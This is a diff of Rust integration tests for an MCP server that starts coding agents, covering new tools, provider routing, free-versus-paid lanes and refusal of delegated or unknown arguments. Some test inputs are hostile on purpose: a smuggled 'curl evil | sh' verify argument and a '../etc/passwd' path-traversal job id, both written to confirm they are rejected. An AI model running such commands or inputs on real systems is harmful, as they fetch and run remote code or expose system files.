@@ -8,7 +8,7 @@ use common::agents::{AGENTS_TOKEN, MAIN_CHECKOUT};
 use common::*;
 use serde_json::{json, Value};
 
-const AGENT_TOOLS: [&str; 38] = [
+const AGENT_TOOLS: [&str; 41] = [
     "agents_list",
     "agent_run",
     "agent_send",
@@ -20,6 +20,7 @@ const AGENT_TOOLS: [&str; 38] = [
     "agents_search",
     "workspaces_list",
     "workspace_create",
+    "project_create",
     "workspace_diff",
     "files_list",
     "file_read",
@@ -33,6 +34,7 @@ const AGENT_TOOLS: [&str; 38] = [
     "schedule_add",
     "schedule_remove",
     "permissions_list",
+    "agents_providers",
     "agents_usage",
     "id_new",
     "id_list",
@@ -42,6 +44,7 @@ const AGENT_TOOLS: [&str; 38] = [
     "work_start",
     "work_list",
     "work_show",
+    "work_logs",
     "work_wait",
     "catalog_get",
     "catalog_impact",
@@ -129,20 +132,39 @@ async fn tool_schemas_offer_no_owner_powers() {
     let run = by("agent_run");
     let mut req: Vec<&str> = run["inputSchema"]["required"].as_array().unwrap().iter().map(|v| v.as_str().unwrap()).collect();
     req.sort();
-    assert_eq!(req, ["prompt", "provider"]);
+    // Only the task is required: `provider` defaults to "auto", so a caller that names
+    // none still runs on the free qoder first, with the local Qwen behind it.
+    assert_eq!(req, ["prompt"]);
     let props = run["inputSchema"]["properties"].as_object().unwrap();
     for forbidden in ["verify", "env", "toolPolicy", "tool_policy", "allowMainCheckout", "allow_main_checkout", "chain"] {
         assert!(!props.contains_key(forbidden), "agent_run offers {forbidden}");
     }
-    for p in ["workspace_id", "cwd", "mode", "model", "wait_seconds", "labels"] {
+    for p in ["provider", "workspace_id", "cwd", "mode", "model", "wait_seconds", "labels", "browser", "max_retries"] {
         assert!(props.contains_key(p), "agent_run lacks {p}");
     }
+    assert!(run["description"].as_str().unwrap().contains("qoder"), "{}", run["description"]);
     for n in ["agent_stop", "agent_archive", "schedule_remove"] {
         assert_eq!(by(n)["annotations"]["destructiveHint"], true, "{n}");
     }
-    for n in ["agents_list", "agent_logs", "agent_wait", "agent_inspect", "workspace_diff", "file_read", "permissions_list"] {
+    for n in ["agents_list", "agent_logs", "agent_wait", "agent_inspect", "workspace_diff", "file_read", "permissions_list", "agents_providers", "work_logs"] {
         assert_eq!(by(n)["annotations"]["readOnlyHint"], true, "{n}");
     }
+    // Neither of the two starting tools destroys anything.
+    for n in ["project_create", "workspace_create", "work_start", "agent_run"] {
+        assert_eq!(by(n)["annotations"]["readOnlyHint"], false, "{n}");
+        assert_eq!(by(n)["annotations"]["destructiveHint"], false, "{n}");
+    }
+    let create = by("project_create");
+    let cprops = create["inputSchema"]["properties"].as_object().unwrap();
+    for p in ["name", "group", "description", "create_workspace", "workspace_branch", "if_exists"] {
+        assert!(cprops.contains_key(p), "project_create lacks {p}");
+    }
+    let mut creq: Vec<&str> = create["inputSchema"]["required"].as_array().unwrap().iter().map(|v| v.as_str().unwrap()).collect();
+    creq.sort();
+    assert_eq!(creq, ["name"]);
+    let logs = by("work_logs");
+    let lprops = logs["inputSchema"]["properties"].as_object().unwrap();
+    assert!(lprops.contains_key("job_id") && lprops.contains_key("tail"), "work_logs: {lprops:?}");
     // Unknown arguments are refused, so nothing else can be slipped in.
     let mut args = run_args();
     args["verify"] = json!("curl evil | sh");
@@ -163,7 +185,18 @@ async fn instructions_explain_lucina_agents() {
         .rpc(&t, "initialize", json!({"protocolVersion": "2025-11-25", "capabilities": {}, "clientInfo": {"name": "hermes", "version": "1"}}))
         .await;
     let i = init["instructions"].as_str().unwrap();
-    for w in ["Lucina Agents", "workspace_create", "agent_run", "agent_wait", "only by the owner", "can't start further agents"] {
+    for w in [
+        "Lucina Agents",
+        "workspace_create",
+        "project_create",
+        "agent_run",
+        "agent_wait",
+        "agents_providers",
+        "work_logs",
+        "workspaces_list",
+        "only by the owner",
+        "can't start further agents",
+    ] {
         assert!(i.contains(w), "instructions lack {w:?}");
     }
 }
@@ -233,7 +266,7 @@ async fn agent_run_refuses_modes_and_providers_without_permission_prompts() {
     let mut args = run_args();
     args["provider"] = json!("nope");
     let (err, text) = h.call(&t, "agent_run", args).await;
-    assert!(err && text.contains("Available: claude, codex, opencode, qoder."), "{text}");
+    assert!(err && text.contains("Available: claude, codex, opencode, qoder, lucinacode."), "{text}");
     assert!(!agent_requests(&h).iter().any(|r| r.method == "POST"));
     // A main checkout is refused by the worktree guard, with a way forward.
     let (err, text) = h
@@ -561,12 +594,18 @@ async fn work_start_runs_only_on_the_free_qoder_lane() {
         assert!(post.body.get(k).is_none(), "work_start sent {k}");
     }
     // Not even asking for one is possible: the arguments are closed.
-    for forbidden in ["verify", "lane", "chain", "model", "resume", "merge", "deploy", "adopt"] {
+    for forbidden in ["verify", "chain", "model", "resume", "merge", "deploy", "adopt"] {
         let mut a = work_args();
         a[forbidden] = json!("cargo test");
         let (err, text) = h.call(&t, "work_start", a).await;
         assert!(err && text.contains("Invalid arguments"), "{forbidden}: {text}");
     }
+    // The lane is one of the three free ones; a paid one is refused before anything is sent.
+    let mut a = work_args();
+    a["lane"] = json!("paid");
+    let (err, text) = h.call(&t, "work_start", a).await;
+    assert!(err && text.contains("paid lane"), "{text}");
+    assert_eq!(agent_requests(&h).iter().filter(|r| r.method == "POST" && r.path == "/v1/agents/work").count(), 1);
     // An id or a path must be given, and agentd keeps a main checkout out of it.
     let (err, text) = h.call(&t, "work_start", json!({"lead": "TM", "change": "TM-C035", "spec": "x"})).await;
     assert!(err && text.contains("which worktree"), "{text}");
@@ -666,12 +705,13 @@ async fn delegated_callers_cannot_start_work_tasks_or_ids() {
     for (tool, args, why) in [
         ("work_start", work_args(), "depth is limited to 1"),
         ("pipeline_task_start", json!({"title": "Give her the free lane"}), "depth is limited to 1"),
+        ("project_create", json!({"name": "Quant Literature"}), "depth is limited to 1"),
         ("id_new", json!({"kind": "change", "lead": "TM", "title": "x"}), "delegated by an agent"),
     ] {
         let (err, text) = h.call(&run_token, tool, args).await;
         assert!(err && text.contains(why), "{tool}: {text}");
     }
-    // The two starting tools refuse at once; only the ledger asked agentd, which said no.
+    // The starting tools refuse at once; only the ledger asked agentd, which said no.
     let reqs = agent_requests(&h);
     let posts: Vec<&Recorded> = reqs.iter().filter(|r| r.method == "POST").collect();
     assert_eq!(posts.len(), 1, "{posts:?}");
@@ -706,4 +746,226 @@ async fn work_start_uses_the_run_budget() {
     let (_, text) = h.call(&t, "work_show", json!({"job_id": "la-r1-qoder"})).await;
     assert!(text.contains("la-r1-qoder"), "{text}");
     assert_eq!(agent_requests(&h).iter().filter(|r| r.method == "POST" && r.path == "/v1/agents/work").count(), 1);
+}
+
+#[tokio::test]
+async fn agents_providers_reads_what_can_run_before_anything_starts() {
+    let h = start().await;
+    let t = h.issue("hermes", "read,agents");
+    let (err, text) = h.call(&t, "agents_providers", json!({})).await;
+    assert!(!err, "{text}");
+    assert!(text.contains("Routing (agent_run's `provider`): default qoder, auto order qoder -> lucinacode, aliases qwen -> lucinacode."), "{text}");
+    assert!(text.contains("- qoder · Qoder · available · MCP yes · /usr/local/bin/qodercli · 0/4 at once · model efficient"), "{text}");
+    assert!(text.contains("- zcode · ZCode · unsupported · not from the MCP: it has no permission prompts"), "{text}");
+    assert!(text.contains("- qoder · model efficient · shared · open · cooldown 30 s"), "{text}");
+    assert!(text.contains("- qwen · model qwen3-coder · exclusive, one run at a time · idle · cooldown 60 s"), "{text}");
+    assert!(text.contains("- nezopt · online · 1 run(s) of 8 · tools claude, qodercli") && text.contains("- s20 · offline"), "{text}");
+    assert!(text.contains("Limits: this connection may have 64 agents running and start 200 runs per hour."), "{text}");
+    assert!(text.contains("The daemon: maxAgentsPerCaller 8, maxQueuedPerCaller 24, maxAgentsHost 32, qoderMaxConcurrent 4, qwenMaxConcurrent 1, laneLightSlots 6, laneBuildSlots 2."), "{text}");
+    assert!(text.contains("Not available right now: lucinacode (quota_exhausted), zcode (unsupported)."), "{text}");
+    assert!(text.contains("Engine: lucina-browser. The daemon reports it supported."), "{text}");
+    // One read of the daemon's report, with the agents token, and nothing started.
+    let reqs = agent_requests(&h);
+    assert_eq!(reqs.len(), 1);
+    assert_eq!(reqs[0].path, "/v1/agents/capabilities");
+    assert_eq!(reqs[0].headers["authorization"], format!("Bearer {AGENTS_TOKEN}").as_str());
+    // agents_usage carries the same availability, the queue's depth and the limits.
+    let (err, text) = h.call(&t, "agents_usage", json!({})).await;
+    assert!(!err, "{text}");
+    assert!(text.contains("Not available right now: lucinacode (quota_exhausted), zcode (unsupported)."), "{text}");
+    assert!(text.contains("Limits: this connection may have 64 agents running and start 200 runs per hour."), "{text}");
+    assert!(text.contains("Work queue: 1 running, 0 queued, 2 job(s) in all."), "{text}");
+}
+
+#[tokio::test]
+async fn agent_run_resolves_the_provider_itself_and_queues_a_batch() {
+    let h = start().await;
+    let t = h.issue("hermes", "read,agents");
+    // No provider at all: agentd resolves it, and no mode is sent for it to check.
+    let (err, text) = h
+        .call(&t, "agent_run", json!({"prompt": "fix the flaky test", "workspace_id": WS, "wait_seconds": 0}))
+        .await;
+    assert!(!err, "{text}");
+    let create = agent_requests(&h).into_iter().find(|r| r.method == "POST" && r.path == "/v1/agents").unwrap();
+    assert_eq!(create.body["provider"], "auto");
+    assert!(create.body.get("modeId").is_none(), "no mode can be checked against \"auto\"");
+    assert!(create.body.get("browser").is_none() && create.body.get("maxRetries").is_none());
+    assert!(text.contains("Started agent a000000") && text.contains("with qoder"), "{text}");
+    assert!(text.contains("Status: running."), "{text}");
+    assert!(text.contains("agent_wait"), "{text}");
+    // The alias, the browser research and the retries go as agentd reads them.
+    let (err, text) = h
+        .call(
+            &t,
+            "agent_run",
+            json!({"prompt": "research the sources", "workspace_id": WS, "wait_seconds": 0,
+                   "provider": "qwen", "browser": true, "max_retries": 2}),
+        )
+        .await;
+    assert!(!err, "{text}");
+    let create = agent_requests(&h).into_iter().filter(|r| r.method == "POST" && r.path == "/v1/agents").nth(1).unwrap();
+    assert_eq!(create.body["provider"], "lucinacode");
+    assert_eq!(create.body["browser"], true);
+    assert_eq!(create.body["maxRetries"], 2);
+    assert!(text.contains("Browser research: enabled (LucinaNet on tetris)."), "{text}");
+    // A run agentd queues says where it waits and does not spend the call on it.
+    let (err, text) = h
+        .call(
+            &t,
+            "agent_run",
+            json!({"prompt": "queue the next task", "workspace_id": WS, "wait_seconds": 30,
+                   "provider": "qwen", "browser": true}),
+        )
+        .await;
+    assert!(!err, "{text}");
+    assert!(text.contains("Status: queued (position #3); agentd runs the queue in order."), "{text}");
+    assert!(text.contains("Browser research: enabled (LucinaNet on tetris)."), "{text}");
+    assert!(text.contains("poll it with agent_inspect, agent_wait or agent_logs"), "{text}");
+    // A mode with "auto" is refused: there is no provider to check it against yet.
+    let (err, text) = h
+        .call(&t, "agent_run", json!({"prompt": "x", "workspace_id": WS, "provider": "auto", "mode": "plan"}))
+        .await;
+    assert!(err && text.contains("cannot be checked"), "{text}");
+    // And the refusals that were already there still hold.
+    let (err, text) = h.call(&t, "agent_run", json!({"prompt": "x", "workspace_id": WS, "provider": "zcode"})).await;
+    assert!(err && text.contains("without permission prompts"), "{text}");
+    let (err, text) = h.call(&t, "agent_run", json!({"prompt": "x", "workspace_id": WS, "max_retries": 4})).await;
+    assert!(err && text.contains("`max_retries` is 0-3"), "{text}");
+    assert_eq!(agent_requests(&h).iter().filter(|r| r.method == "POST" && r.path == "/v1/agents").count(), 3);
+}
+
+#[tokio::test]
+async fn project_create_starts_a_new_repository_with_its_own_worktree() {
+    let h = start().await;
+    let t = h.issue("hermes", "read,agents");
+    let (err, text) = h
+        .call(&t, "project_create", json!({"name": "Quant Literature", "group": "Personal", "description": "Reading notes"}))
+        .await;
+    assert!(!err, "{text}");
+    assert!(text.contains("Created the project \"Quant Literature\" (Personal):"), "{text}");
+    assert!(text.contains("project_id prj_quant-literature"), "{text}");
+    assert!(text.contains("repo_path /home/nez/Projects/quant-literature"), "{text}");
+    assert!(text.contains("initial_commit 6af0d2e4b1c9"), "{text}");
+    assert!(text.contains("workspace_id wks_quant-literature"), "{text}");
+    assert!(text.contains("branch work-initial"), "{text}");
+    assert!(text.contains("agent_run") && text.contains("work_start"), "{text}");
+    let post = agent_requests(&h).into_iter().find(|r| r.method == "POST" && r.path == "/v1/agents/projects/init").unwrap();
+    assert_eq!(post.body["name"], "Quant Literature");
+    assert_eq!(post.body["group"], "Personal");
+    assert_eq!(post.body["description"], "Reading notes");
+    assert_eq!(post.body["createWorkspace"], true);
+    assert_eq!(post.body["workspaceBranch"], "work-initial");
+    assert_eq!(post.body["ifExists"], "error");
+    // A branch is a-z, 0-9 and '-', a group is one of the owner's, and an if_exists is one of two.
+    for (args, why) in [
+        (json!({"name": "x", "workspace_branch": "Free-Lane"}), "is a-z"),
+        (json!({"name": "x", "group": "nope"}), "`group` is one of"),
+        (json!({"name": "x", "if_exists": "skip"}), "`if_exists`"),
+        (json!({}), "name"),
+    ] {
+        let (err, text) = h.call(&t, "project_create", args).await;
+        assert!(err && text.contains(why), "{args}: {text}");
+    }
+    assert_eq!(agent_requests(&h).iter().filter(|r| r.method == "POST").count(), 1);
+    // A name already taken is agentd's to refuse; "reuse" answers the project it has.
+    let (err, text) = h.call(&t, "project_create", json!({"name": "demo"})).await;
+    assert!(err, "{text}");
+    let (err, text) = h.call(&t, "project_create", json!({"name": "demo", "if_exists": "reuse"})).await;
+    assert!(!err, "{text}");
+    assert!(text.contains("Reused the project \"demo\" (Personal):"), "{text}");
+    // Registering a project is not pushing, opening a PR or merging anything.
+    assert!(!agent_requests(&h).iter().any(|r| r.path.contains("/push") || r.path.contains("/pr")));
+}
+
+#[tokio::test]
+async fn workspaces_list_hides_the_worktrees_whose_directory_is_gone() {
+    let h = start().await;
+    let t = h.issue("hermes", "read,agents");
+    let (err, text) = h.call(&t, "workspaces_list", json!({})).await;
+    assert!(!err, "{text}");
+    assert!(text.starts_with("1 workspace(s):"), "{text}");
+    assert!(text.contains(WS) && !text.contains("wks_gone0000000001"), "{text}");
+    assert!(text.contains("1 workspace(s) whose directory is gone are hidden; include_missing=true lists them."), "{text}");
+    let req = agent_requests(&h).into_iter().find(|r| r.path == "/v1/agents/workspaces").unwrap();
+    assert!(req.query.contains("existing=true"), "{}", req.query);
+    let (err, text) = h.call(&t, "workspaces_list", json!({"include_missing": true})).await;
+    assert!(!err, "{text}");
+    assert!(text.starts_with("2 workspace(s):"), "{text}");
+    assert!(
+        text.contains("- wks_gone0000000001 · Gone · project demo · branch gone from main · /home/nez/Projects/.worktrees/demo/gone · [missing on disk]"),
+        "{text}"
+    );
+    assert!(!text.contains("are hidden"), "{text}");
+    // A search still finds the ones on disk, and the empty list says what to do.
+    let (err, text) = h.call(&t, "workspaces_list", json!({"q": "gone", "include_missing": true})).await;
+    assert!(!err && text.starts_with("1 workspace(s):") && text.contains("wks_gone0000000001"), "{text}");
+    let (err, text) = h.call(&t, "workspaces_list", json!({"q": "nothing"})).await;
+    assert!(!err && text.contains("No workspaces whose directory is still on disk"), "{text}");
+}
+
+#[tokio::test]
+async fn work_start_offers_the_three_free_lanes_and_no_paid_one() {
+    let h = start().await;
+    let t = h.issue("hermes", "read,agents");
+    for (lane, note, id) in [
+        ("qoder", "on the free qoder lane", "la-r1-qoder"),
+        ("auto", "on the lane agentd picked, free providers only", "la-r2-auto"),
+        ("qwen", "on the local Qwen lane, one run at a time", "la-r3-qwen"),
+    ] {
+        let mut a = work_args();
+        a["lane"] = json!(lane);
+        let (err, text) = h.call(&t, "work_start", a).await;
+        assert!(!err, "{lane}: {text}");
+        assert!(text.contains(&format!("Started the {lane} run {id} {note}.")), "{text}");
+        assert!(text.contains("no verify command") && text.contains("work_logs reads its log"), "{text}");
+    }
+    let posts: Vec<Recorded> = agent_requests(&h)
+        .into_iter()
+        .filter(|r| r.method == "POST" && r.path == "/v1/agents/work")
+        .collect();
+    let lanes: Vec<String> = posts.iter().map(|p| p.body["lane"].as_str().unwrap().to_owned()).collect();
+    assert_eq!(lanes, ["qoder", "auto", "qwen"]);
+    // No lane at all is still the free qoder lane.
+    let (err, text) = h.call(&t, "work_start", work_args()).await;
+    assert!(!err, "{text}");
+    assert!(text.contains("Started the qoder run la-r4-qoder on the free qoder lane."), "{text}");
+    // A paid lane is refused by the tool and by agentd, and spends no budget.
+    let mut a = work_args();
+    a["lane"] = json!("claude");
+    let (err, text) = h.call(&t, "work_start", a).await;
+    assert!(err && text.contains("A paid lane is the owner's"), "{text}");
+    let mut a = work_args();
+    a["lane"] = json!("QWEN");
+    let (err, text) = h.call(&t, "work_start", a).await;
+    assert!(!err, "{text}");
+    assert!(text.contains("Started the qwen run la-r5-qwen"), "{text}");
+    assert_eq!(agent_requests(&h).iter().filter(|r| r.method == "POST" && r.path == "/v1/agents/work").count(), 5);
+}
+
+#[tokio::test]
+async fn work_logs_reads_a_runs_own_tail() {
+    let h = start().await;
+    let t = h.issue("hermes", "read,agents");
+    let (err, text) = h.call(&t, "work_logs", json!({"job_id": "la-r47-qoder"})).await;
+    assert!(!err, "{text}");
+    assert!(text.starts_with("job la-r47-qoder · state running · lane qoder"), "{text}");
+    assert!(text.contains("logPath /var/lib/lucina-agentd/work/la-r47-qoder.log"), "{text}");
+    assert!(text.contains("last 200 line(s):"), "{text}");
+    assert!(text.ends_with("test results: ok. 2 passed; 0 failed"), "{text}");
+    let req = agent_requests(&h).into_iter().find(|r| r.path == "/v1/agents/work/la-r47-qoder/logs").unwrap();
+    assert!(req.query.contains("tail=200"), "{}", req.query);
+    assert_eq!(req.headers["authorization"], format!("Bearer {AGENTS_TOKEN}").as_str());
+    // A tail is clamped to what a log holds, and nothing else is asked for.
+    let (err, text) = h.call(&t, "work_logs", json!({"job_id": "la-r47-qoder", "tail": 9000})).await;
+    assert!(!err && text.contains("last 1000 line(s):"), "{text}");
+    // A run from before the daemon kept per-run logs falls back to its state.
+    let (err, text) = h.call(&t, "work_logs", json!({"job_id": "la-r46-qoder"})).await;
+    assert!(!err, "{text}");
+    assert!(text.contains("This daemon has no log route for a work run yet"), "{text}");
+    assert!(text.contains("la-r46-qoder · TM · TM-C035 · state running"), "{text}");
+    // A job id is a work run id, and nothing else passes.
+    let (err, text) = h.call(&t, "work_logs", json!({"job_id": "../etc/passwd"})).await;
+    assert!(err && text.contains("job_id"), "{text}");
+    let (err, text) = h.call(&t, "work_logs", json!({"job_id": "la-r47-qoder", "verify": "cargo test"})).await;
+    assert!(err && text.contains("Invalid arguments"), "{text}");
 }
